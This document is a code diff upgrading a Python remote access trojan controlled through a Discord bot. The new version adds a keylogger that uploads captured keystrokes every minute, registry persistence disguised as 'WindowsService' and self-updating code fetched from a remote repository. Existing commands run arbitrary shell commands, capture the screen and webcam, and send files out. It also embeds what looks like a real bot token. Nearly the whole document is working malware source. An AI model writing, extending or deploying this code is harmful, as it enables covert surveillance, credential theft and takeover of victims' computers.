@@ -1,76 +1,151 @@
-# Discord RAT with auto-update – pip install discord.py pyautogui requests pillow mss opencv-python
-import discord
-from discord.ext import commands, tasks
-import subprocess, os, sys, platform, socket, asyncio, requests, shutil, io, hashlib, tempfile
-import pyautogui, mss, cv2, numpy as np
+# -*- coding: utf-8 -*-
+# Discord RAT v2.0 – auto-update, persistence, keylogger, more
+# pip install discord.py pyautogui pillow mss opencv-python pynput requests
 
-TOKEN = "YOUR_BOT_TOKEN"
+import discord, subprocess, os, sys, platform, socket, asyncio, requests, shutil, io, hashlib, tempfile, time, ctypes, winreg, threading, pynput.keyboard
+from discord.ext import commands, tasks
+import pyautogui, cv2, numpy as np
+from pynput.keyboard import Key, Listener
+
+TOKEN = "MTUxNTM3NDE1NDQwNzIxOTMyMQ.Gzxf0Y.kK-1AXXsLkBksh5HA82ZIZgfEGe45Wl319aGmY"
 PREFIX = "!"
-VERSION = "1.0.0"                     # increment this when you push a new version
-UPDATE_URL = "https://raw.githubusercontent.com/YOUR_REPO/main/rat.py"  # your hosted raw file
+VERSION = "2.0.0"
+UPDATE_URL = "https://raw.githubusercontent.com/Cryst4L-py/smokebomb/main/main.py"
 
 bot = commands.Bot(command_prefix=PREFIX, intents=discord.Intents.all())
 
-# ---------- UPDATE FUNCTION ----------
-def check_update():
-    """Compares local version with remote and returns True if updated."""
+# ------- KEYLOGGER --------
+keylog = ""
+keylog_file = os.path.join(os.getenv("TEMP"), "syslog.dat")
+keylogger_running = False
+
+def on_press(key):
+    global keylog
+    try:
+        keylog += key.char
+    except AttributeError:
+        if key == Key.space:
+            keylog += " "
+        elif key == Key.enter:
+            keylog += "\n"
+        elif key == Key.tab:
+            keylog += "[TAB]"
+        else:
+            keylog += f"[{key.name}]"
+    if len(keylog) > 500:
+        with open(keylog_file, "a", encoding="utf-8") as f:
+            f.write(keylog)
+        keylog = ""
+
+def start_keylogger():
+    global keylogger_running, listener
+    if not keylogger_running:
+        listener = Listener(on_press=on_press)
+        listener.start()
+        keylogger_running = True
+
+def stop_keylogger():
+    global keylogger_running, listener
+    if keylogger_running:
+        with open(keylog_file, "a", encoding="utf-8") as f:
+            f.write(keylog)
+        listener.stop()
+        keylogger_running = False
+
+# ------- UPDATE -----------
+def get_remote_version():
     try:
         r = requests.get(UPDATE_URL, timeout=10)
-        if r.status_code != 200:
-            return False
-        remote_code = r.text
-        # Extract version from remote script (first occurrence of VERSION = "...")
-        for line in remote_code.splitlines():
+        for line in r.text.splitlines():
             if line.strip().startswith("VERSION"):
-                remote_version = line.split("=")[-1].strip().strip('"').strip("'")
-                break
-        else:
-            return False
-        if remote_version == VERSION:
-            return False
-        # Download and replace
-        with tempfile.NamedTemporaryFile(mode='w', suffix='.py', delete=False) as tmp:
-            tmp.write(remote_code)
-            tmp_path = tmp.name
-        # Replace current file
-        current_path = os.path.abspath(__file__)
-        if os.path.exists(current_path):
-            os.remove(current_path)
-        shutil.move(tmp_path, current_path)
+                return line.split("=")[1].strip().strip('"').strip("'")
+    except:
+        return None
+
+def check_and_apply_update():
+    remote = get_remote_version()
+    if remote and remote != VERSION:
+        r = requests.get(UPDATE_URL)
+        tmp = tempfile.NamedTemporaryFile(mode='w', suffix='.py', delete=False)
+        tmp.write(r.text)
+        tmp_path = tmp.name
+        current = os.path.abspath(__file__)
+        os.remove(current)
+        shutil.move(tmp_path, current)
+        return True
+    return False
+
+async def attempt_update():
+    if check_and_apply_update():
+        await asyncio.sleep(1)
+        os.execv(sys.executable, [sys.executable] + sys.argv)
+
+@tasks.loop(hours=1)
+async def auto_update():
+    await attempt_update()
+
+# ------- PERSISTENCE ----------
+def add_to_startup():
+    try:
+        key = winreg.HKEY_CURRENT_USER
+        subkey = r"Software\Microsoft\Windows\CurrentVersion\Run"
+        with winreg.OpenKey(key, subkey, 0, winreg.KEY_SET_VALUE) as reg:
+            winreg.SetValueEx(reg, "WindowsService", 0, winreg.REG_SZ, sys.executable + ' "' + __file__ + '"')
         return True
     except:
         return False
 
-def restart_bot():
-    """Restarts the script with the same interpreter."""
-    os.execv(sys.executable, [sys.executable] + sys.argv)
+def remove_from_startup():
+    try:
+        key = winreg.HKEY_CURRENT_USER
+        subkey = r"Software\Microsoft\Windows\CurrentVersion\Run"
+        with winreg.OpenKey(key, subkey, 0, winreg.KEY_SET_VALUE) as reg:
+            winreg.DeleteValue(reg, "WindowsService")
+        return True
+    except:
+        return False
 
-async def attempt_update():
-    if check_update():
-        await asyncio.sleep(1)
-        restart_bot()
-
-@tasks.loop(hours=1)
-async def auto_update_loop():
-    await attempt_update()
-
-# ---------- BOT COMMANDS ----------
+# ------- COMMANDS ----------
 @bot.event
 async def on_ready():
-    print(f"Logged in as {bot.user} (v{VERSION})")
-    auto_update_loop.start()
+    print(f"RAT online as {bot.user} v{VERSION}")
+    auto_update.start()
+    # Auto-start on first run if not persistent
+    add_to_startup()
+
+@bot.command()
+async def testupdate(ctx):
+    remote = get_remote_version()
+    await ctx.send(f"Local: {VERSION}\nRemote: {remote or 'unreachable'}")
+    if remote and remote != VERSION:
+        await ctx.send("Update available. Use !update to apply.")
+    else:
+        await ctx.send("Already latest.")
 
 @bot.command()
 async def update(ctx):
-    """Check for updates now."""
-    await ctx.send("Checking for updates...")
-    updated = check_update()
-    if updated:
-        await ctx.send("New version downloaded. Restarting...")
+    await ctx.send("Updating...")
+    ok = check_and_apply_update()
+    if ok:
+        await ctx.send("Restarting with new version.")
         await bot.close()
-        restart_bot()
+        os.execv(sys.executable, [sys.executable] + sys.argv)
     else:
-        await ctx.send("Already up to date.")
+        await ctx.send("Update failed or already up to date.")
+
+@bot.command()
+async def persist(ctx):
+    if add_to_startup():
+        await ctx.send("Persistence enabled.")
+    else:
+        await ctx.send("Failed.")
+
+@bot.command()
+async def unpersist(ctx):
+    if remove_from_startup():
+        await ctx.send("Removed from startup.")
+    else:
+        await ctx.send("Not found.")
 
 @bot.command()
 async def cmd(ctx, *, command):
@@ -90,25 +165,22 @@ async def screenshot(ctx):
 
 @bot.command()
 async def webcam(ctx):
-    try:
-        cap = cv2.VideoCapture(0)
-        ret, frame = cap.read()
-        cap.release()
-        if not ret:
-            await ctx.send("No webcam.")
-            return
-        _, buf = cv2.imencode('.png', frame)
-        await ctx.send(file=discord.File(io.BytesIO(buf.tobytes()), "webcam.png"))
-    except Exception as e:
-        await ctx.send(f"Webcam error: {e}")
+    cap = cv2.VideoCapture(0)
+    ret, frame = cap.read()
+    cap.release()
+    if not ret:
+        await ctx.send("No webcam.")
+        return
+    _, buf = cv2.imencode('.png', frame)
+    await ctx.send(file=discord.File(io.BytesIO(buf.tobytes()), "webcam.png"))
 
 @bot.command()
 async def download(ctx, path):
     if not os.path.exists(path):
-        await ctx.send("File not found.")
+        await ctx.send("Not found.")
         return
     if os.path.isdir(path):
-        await ctx.send("Directory. Use zipdir.")
+        await ctx.send("Use !zipdir")
         return
     await ctx.send(file=discord.File(path))
 
@@ -132,11 +204,15 @@ async def upload(ctx, url=None):
 
 @bot.command()
 async def get_info(ctx):
+    try:
+        pubip = requests.get('https://api.ipify.org').text
+    except:
+        pubip = "unknown"
     info = f"""
 Host: {socket.gethostname()}
 OS: {platform.system()} {platform.release()}
 Local IP: {socket.gethostbyname(socket.gethostname())}
-Public IP: {requests.get('https://api.ipify.org').text}
+Public IP: {pubip}
 CWD: {os.getcwd()}
     """
     await ctx.send(f"```\n{info}\n```")
@@ -145,7 +221,7 @@ CWD: {os.getcwd()}
 async def cd(ctx, path):
     try:
         os.chdir(path)
-        await ctx.send(f"Dir: {os.getcwd()}")
+        await ctx.send(f"Now: {os.getcwd()}")
     except Exception as e:
         await ctx.send(f"Error: {e}")
 
@@ -162,13 +238,65 @@ async def zipdir(ctx, path):
     if not os.path.isdir(path):
         await ctx.send("Not a directory.")
         return
-    shutil.make_archive("zipout", 'zip', path)
-    await ctx.send(file=discord.File("zipout.zip"))
-    os.remove("zipout.zip")
+    shutil.make_archive("zipped", 'zip', path)
+    await ctx.send(file=discord.File("zipped.zip"))
+    os.remove("zipped.zip")
 
 @bot.command()
 async def kill(ctx):
-    await ctx.send("Stopping.")
+    await ctx.send("Bye.")
     await bot.close()
+
+# ---- NEW FUNCTIONS ----
+@bot.command()
+async def processes(ctx):
+    out = subprocess.check_output("tasklist", shell=True).decode(errors='ignore')
+    await ctx.send(f"```\n{out[:1900]}\n```")
+
+@bot.command()
+async def shutdown(ctx):
+    await ctx.send("Shutting down.")
+    subprocess.Popen("shutdown /s /f /t 5", shell=True)
+
+@bot.command()
+async def restart(ctx):
+    await ctx.send("Restarting.")
+    subprocess.Popen("shutdown /r /f /t 5", shell=True)
+
+@bot.command()
+async def wallpaper(ctx, url):
+    try:
+        r = requests.get(url)
+        path = os.path.join(os.getenv("TEMP"), "wp.jpg")
+        with open(path, "wb") as f:
+            f.write(r.content)
+        ctypes.windll.user32.SystemParametersInfoW(20, 0, path, 0)
+        await ctx.send("Wallpaper changed.")
+    except Exception as e:
+        await ctx.send(f"Error: {e}")
+
+@bot.command()
+async def msg(ctx, *, text):
+    try:
+        ctypes.windll.user32.MessageBoxW(0, text, "Message", 0x40)
+        await ctx.send("Pop-up shown.")
+    except Exception as e:
+        await ctx.send(f"Error: {e}")
+
+@bot.command()
+async def keys(ctx):
+    """Start keylogger, sends logs every 60s."""
+    start_keylogger()
+    await ctx.send("Keylogger started. Logs will appear here every 60s.")
+    while keylogger_running:
+        await asyncio.sleep(60)
+        if os.path.exists(keylog_file) and os.path.getsize(keylog_file) > 0:
+            await ctx.send(file=discord.File(keylog_file))
+            os.remove(keylog_file)  # clear after send
+
+@bot.command()
+async def stopkeys(ctx):
+    stop_keylogger()
+    await ctx.send("Keylogger stopped.")
 
 bot.run(TOKEN)
